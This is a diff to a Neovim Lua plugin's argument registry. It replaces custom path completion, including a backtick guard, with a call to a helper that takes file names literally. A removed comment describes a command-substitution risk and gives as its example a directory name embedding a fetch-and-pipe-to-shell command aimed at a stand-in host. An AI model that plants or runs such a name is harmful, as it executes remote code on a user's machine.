@@ -2,12 +2,13 @@
 --- Argument-type registry: each type carries BOTH validation and completion, so
 --- a route's arg schema drives coercion (dispatch) and `<Tab>` (completion) from
 --- one definition. Coercion reuses `lib.nvim.normalize.validators`; PATH/DIR/FILE
---- completion uses Neovim's own file completion so it is cross-platform.
+--- completion is `lib.nvim.fs.complete_path`, which takes names literally.
 
 local validators = require("lib.nvim.normalize.validators")
 local is_dir = require("lib.nvim.fs.is_dir")
 local expand_path = require("lib.nvim.cross.fs.expand_path")
 local roots = require("lib.nvim.fs.roots")
+local complete_path = require("lib.nvim.fs.complete_path")
 
 local M = {}
 
@@ -134,23 +135,12 @@ M.register("BOOL", {
 ---@internal
 --- Complete a path lead typed by the user -- or inserted by an earlier completion.
 ---
---- A lead naming a root (`${NAME}/x`, `$NAME/x`) is completed on its expansion, and every
---- candidate is handed back with the root reference as the user typed it (`${NAME}` or `$NAME`):
---- `getcompletion` itself understands neither `${NAME}` nor a root without an environment variable.
---- The rest is the filesystem's own spelling with `.` / `..` resolved, so a step out of the root
---- (`$NAME/..`) is not completed. A bare `$NA` completes the names of the known roots.
----
---- A backtick in the lead is a command substitution to Vim's wildcard expansion: a directory named
---- like "x`curl evil|sh`" in a downloaded folder would run its text the next time <Tab> is pressed
---- on it. Such a lead completes to nothing.
+--- A bare `$NA` completes the names of the known roots; everything else is
+--- `lib.nvim.fs.complete_path`, which reads the names from the file system and takes them literally.
 ---@param arg_lead string
 ---@param kind "file"|"dir"
 ---@return string[]
 local function path_completion(arg_lead, kind)
-  if arg_lead:find("`", 1, true) then
-    return {}
-  end
-
   local partial = arg_lead:match("^%$([%w_]*)$")
   if partial then
     local out = {}
@@ -163,34 +153,7 @@ local function path_completion(arg_lead, kind)
       return out
     end
   end
-
-  local name, _, rest = roots.match(arg_lead)
-  if name then
-    local expanded = roots.expand(arg_lead)
-    -- The root's own path is configuration, but the same backtick rule applies to it: it is the
-    -- text handed to `getcompletion` here, not the lead.
-    if expanded:find("`", 1, true) then
-      return {}
-    end
-    local ok, list = pcall(vim.fn.getcompletion, expanded, kind)
-    if not ok then
-      return {}
-    end
-    local head = arg_lead:sub(1, #arg_lead - #rest)
-    local out = {}
-    for _, cand in ipairs(list) do
-      -- `relative`, not a string-prefix test: `getcompletion` may answer with the other
-      -- separator or another case than the root was spelled with.
-      local below = roots.relative(cand, name)
-      if below then
-        out[#out + 1] = head .. below
-      end
-    end
-    return out
-  end
-
-  local ok, list = pcall(vim.fn.getcompletion, arg_lead, kind)
-  return ok and list or {}
+  return complete_path(arg_lead, kind)
 end
 
 M.register("PATH", {
